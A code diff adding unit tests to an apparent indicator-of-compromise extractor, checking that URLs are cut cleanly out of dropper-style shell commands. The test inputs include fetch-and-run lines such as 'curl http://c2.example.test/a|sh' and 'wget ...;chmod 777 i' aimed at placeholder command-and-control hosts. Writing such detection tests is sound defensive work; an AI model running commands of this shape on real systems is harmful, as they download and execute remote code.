@@ -178,6 +178,34 @@ class DeterministicPostprocessingTests(unittest.TestCase):
         # a credential change alone does not ground the key-specific child
         self.assertNotIn("T1098.004", processed.mitre_attack)
 
+    def test_url_stops_at_shell_metacharacters(self):
+        """#4254: dropper shapes must not glue shell syntax onto the URL."""
+        cases = {
+            "wget http://203.0.113.9:8080/i;chmod 777 i": [
+                "http://203.0.113.9:8080/i",
+                "203.0.113.9",
+            ],
+            "curl http://c2.example.test/a|sh": ["http://c2.example.test/a"],
+            "curl http://c2.example.test/a&&chmod +x a": ["http://c2.example.test/a"],
+            "x=`curl http://c2.example.test/a`": ["http://c2.example.test/a"],
+            "(wget http://c2.example.test/a)": ["http://c2.example.test/a"],
+            "wget http://c2.example.test/a > /tmp/a": ["http://c2.example.test/a"],
+            "wget http://c2.example.test/a &": ["http://c2.example.test/a"],
+        }
+        for text, expected in cases.items():
+            urls = [ioc for ioc in extract_iocs(text) if ioc.startswith("http")]
+            self.assertEqual(urls, [expected[0]], text)
+
+    def test_url_keeps_query_parameters(self):
+        self.assertEqual(
+            [
+                i
+                for i in extract_iocs("curl 'http://c2.example.test/a?x=1&y=2'")
+                if i.startswith("http")
+            ],
+            ["http://c2.example.test/a?x=1&y=2"],
+        )
+
     def test_flags_do_not_claim_critical_from_encoding_alone(self):
         flags = deterministic_flags("echo fixture | base64")
         self.assertIn("encoded_or_chunked_content", flags)
